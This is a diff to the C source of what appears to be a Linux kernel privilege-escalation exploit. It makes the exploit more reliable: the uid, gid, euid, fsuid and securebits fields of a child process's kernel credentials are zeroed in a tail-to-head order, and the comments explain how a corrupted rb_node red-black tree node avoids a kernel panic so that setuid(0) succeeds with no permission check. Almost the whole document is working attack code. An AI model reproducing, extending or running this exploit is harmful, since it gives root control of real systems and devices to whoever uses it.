@@ -984,6 +984,28 @@ static int proc_uid_at(pid_t pid, int idx)
     return atoi(p);
 }
 
+static void log_proc_ids(pid_t pid)
+{
+    char path[64], buf[1024];
+    int fd, n;
+    char *p;
+
+    snprintf(path, sizeof(path), "/proc/%d/status", (int)pid);
+    fd = open(path, O_RDONLY);
+    if (fd < 0)
+        return;
+    n = (int)read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return;
+    buf[n] = 0;
+    p = strstr(buf, "\nUid:");
+    if (!p)
+        return;
+    p++;
+    logf("[+] child %s\n", p);
+}
+
 static int wr(const char *p, const char *s)
 {
     int fd = open(p, O_WRONLY);
@@ -4302,17 +4324,44 @@ int main(int argc, char **argv)
          * key_fsuid_changed() path -- the child never comes back.
          *
          * Zero the whole uid/gid block first: uid, gid, suid, sgid,
-         * euid, egid, fsuid, fsgid (cred+0x04 .. cred+0x24) with four
-         * 8-byte plants.  After that setresgid(0) and setuid(0) are true
-         * no-ops: no permission check, no LSM transition, no kill.
+         * euid, egid, fsuid, fsgid (cred+0x04 .. cred+0x24) so that
+         * setresgid(0) and setuid(0) are true no-ops: no permission
+         * check, no LSM transition, no kill.
+         *
+         * The write target must also be a benign rb_node.  rb_erase()
+         * with parent == 0 (our zero write) republishes the target as the
+         * victim's timer-tree root, and the exit path keeps walking that
+         * tree: it reads target+0x00 (parent_color), target+0x08
+         * (rb_right) and target+0x10 (rb_left) as pointers.  If any of
+         * them is 2000 the kernel dereferences it and panics (that is
+         * what killed the first v3 run at the reap of plant 1).
+         *
+         * So clear the block from the tail to the head, so that every
+         * target always sits in an all-zero neighbourhood:
+         *   fsuid/fsgid  (cred+0x1c)  needs securebits (0x24) == 0
+         *   euid /egid   (cred+0x14)  needs fsuid    (0x1c) == 0
+         *   suid/sgid   (cred+0x0c)  needs euid     (0x14) == 0
+         *   uid /gid    (cred+0x04)  needs suid     (0x0c) == 0
+         * securebits (cred+0x24) is cleared first when it is not already
+         * 0; the capability words at 0x28.. are 0, so that target is
+         * benign as well.
          */
-        static const unsigned long long zoff[4] = {0, 8, 16, 24};
-        static const char *zname[4] = {"uid_gid", "suid_sgid", "euid_egid",
-                                       "fsuid_fsgid"};
-        /* /proc/<pid>/status "Uid:" order: real, effective, saved, fs */
-        static const int zidx[4] = {0, 2, 1, 3};
+        unsigned long long zoff[5];
+        int zidx[5];
+        int nz = 0;
+        int sb = (int)syscall(SYS_prctl, 28, 0, 0, 0, 0);
 
-        for (int i = 0; i < 4; i++)
+        logf("[+] shell securebits=0x%x\n", sb);
+        if (sb != 0)
+        {
+            zoff[nz] = 0x20; zidx[nz] = -1; nz++; /* securebits */
+        }
+        zoff[nz] = 0x18; zidx[nz] = 3; nz++;     /* fsuid / fsgid */
+        zoff[nz] = 0x10; zidx[nz] = 1; nz++;     /* euid / egid   */
+        zoff[nz] = 0x08; zidx[nz] = 2; nz++;     /* suid / sgid   */
+        zoff[nz] = 0x00; zidx[nz] = 0; nz++;     /* uid  / gid    */
+
+        for (int i = 0; i < nz; i++)
         {
             int landed = 0;
 
@@ -4321,25 +4370,37 @@ int main(int argc, char **argv)
                 struct plant_res r;
 
                 memset(&r, 0, sizeof(r));
-                logf("[+] plant %d/4 %s attempt %d/5 target=%#llx\n", i + 1,
-                     zname[i], a + 1, R + CRED_UID_OFF + zoff[i]);
+                logf("[+] plant %d/%d off=%#llx attempt %d/5 target=%#llx\n",
+                     i + 1, nz, zoff[i], a + 1, R + CRED_UID_OFF + zoff[i]);
                 pool_reset();
                 run_plant(R + CRED_UID_OFF + zoff[i], 1, 0, &r, raw);
                 if (!r.ok)
                     continue;
+                if (zidx[i] < 0)
+                {
+                    landed = 1;
+                    break;
+                }
                 /* the child's own Uid line is the ground truth */
                 if (proc_uid_at(C, zidx[i]) == 0)
                 {
                     landed = 1;
                     break;
                 }
-                logf("[!] %s not zero yet (uid[%d]=%d); retrying\n",
-                     zname[i], zidx[i], proc_uid_at(C, zidx[i]));
+                logf("[!] uid[%d] still %d; retrying\n", zidx[i],
+                     proc_uid_at(C, zidx[i]));
             }
+            /*
+             * A failed plant leaves the next target in a non-zero
+             * neighbourhood, which would panic the kernel at the next
+             * reap.  Abort cleanly instead (the zombie is held, no
+             * panic, the device stays up).
+             */
             if (!landed)
                 park_forever("uid block zeroing failed");
-            logf("[+] %s zeroed\n", zname[i]);
+            logf("[+] plant %d/%d landed (uid[%d])\n", i + 1, nz, zidx[i]);
         }
+        logf("[+] uid/gid block zeroed\n");
     }
     else
     {
@@ -4399,6 +4460,7 @@ int main(int argc, char **argv)
                 park_forever("fake euid fix failed");
         }
     }
+    log_proc_ids(C);
     logf("[+] cred writes landed, waking child\n");
 
     if (write(go_fd, "A", 1) != 1)
